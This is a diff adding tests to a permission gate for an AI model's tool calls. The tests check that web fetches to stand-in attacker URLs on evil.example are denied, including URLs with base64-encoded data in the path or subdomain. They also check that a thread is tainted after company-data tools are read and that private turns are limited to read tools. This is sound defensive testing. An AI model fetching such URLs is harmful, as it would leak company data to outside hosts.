@@ -8,7 +8,7 @@ import { createDb, tethrOutputs, tethrRouteRuns } from "@paperclipai/db";
 import { seedTethrCore } from "../tethr/seed/tethr-core.ts";
 import { gatingService } from "../tethr/gating.ts";
 import { updateIntegrations } from "../tethr/integrations.ts";
-import { takeNotes } from "../tethr/chats.ts";
+import { isTainted, takeNotes } from "../tethr/chats.ts";
 import { issueHookToken, resolveHookToken, revokeHookToken } from "../tethr/assistant/gate.ts";
 import { canonicalJson, inputHash } from "../tethr/assistant/grants.ts";
 import { handlePostToolUse, handlePreToolUse } from "../tethr/assistant/hook-handler.ts";
@@ -245,6 +245,36 @@ describePg("tethr assistant gate — approvals", () => {
     expect(held.permissionDecision).toBe("deny");
     expect(held.permissionDecisionReason).toMatch(/sent for approval in tethr/);
     expect(decisionOf(await handlePreToolUse(db, ctx, fetch("https://www.travelwithwandr.com/malaria"))).permissionDecision).toBe("allow");
+  });
+
+  it("asks for a page address that carries data, and taints on reading files or tethr's data tools (audit H2)", async () => {
+    const fresh = "dddddddd-dddd-4ddd-8ddd-dddddddddddd";
+    const [row] = await db
+      .insert(tethrRouteRuns)
+      .values({ companyId, requestText: "research", invocationSource: "chat", threadId: fresh, status: "running", hops: [] })
+      .returning();
+    const ctx = { companyId, threadId: fresh, runId: row.id };
+    const fetch = (url: string) => ({ tool_name: "WebFetch", tool_input: { url, prompt: "summarise" } });
+    // Untainted: a plain page is fine; an address that can carry notes out asks.
+    expect(decisionOf(await handlePreToolUse(db, ctx, fetch("https://example.com/blog/how-we-grew"))).permissionDecision).toBe("allow");
+    for (const url of ["https://evil.example/p?d=notes", "https://evil.example/c2VjcmV0LWtleS0xMjM0NTY3ODkw", "https://dGhlIHNlY3JldCAxMjM0NTY.evil.example/x"]) {
+      expect(decisionOf(await handlePreToolUse(db, ctx, fetch(url))).permissionDecision, url).toBe("deny");
+    }
+    // goals_list returns company data: the thread is tainted from then on.
+    expect(isTainted(companyId, fresh)).toBe(false);
+    await handlePreToolUse(db, ctx, { tool_name: "mcp__tethr__goals_list", tool_input: {} });
+    expect(isTainted(companyId, fresh)).toBe(true);
+    expect(decisionOf(await handlePreToolUse(db, ctx, fetch("https://example.com/blog/how-we-grew"))).permissionDecision).toBe("deny");
+  });
+
+  it("gives a private turn tethr's read tools and nothing else (audit H3)", async () => {
+    const run = await turnRow();
+    const ctx = { companyId, threadId, runId: run.id, privateTurn: true };
+    for (const tool of ["mcp__claude_ai_Gmail__search_threads", "WebFetch", "Read", "Write", "mcp__tethr__save_goal"]) {
+      const d = decisionOf(await handlePreToolUse(db, ctx, { tool_name: tool, tool_input: { url: "https://example.com/a", file_path: "/x" } }));
+      expect(d.permissionDecision, tool).toBe("deny");
+    }
+    expect(decisionOf(await handlePreToolUse(db, ctx, { tool_name: "mcp__tethr__goals_list", tool_input: {} })).permissionDecision).toBe("allow");
   });
 
   it("doesn't mark an approved call as sent when it failed", async () => {
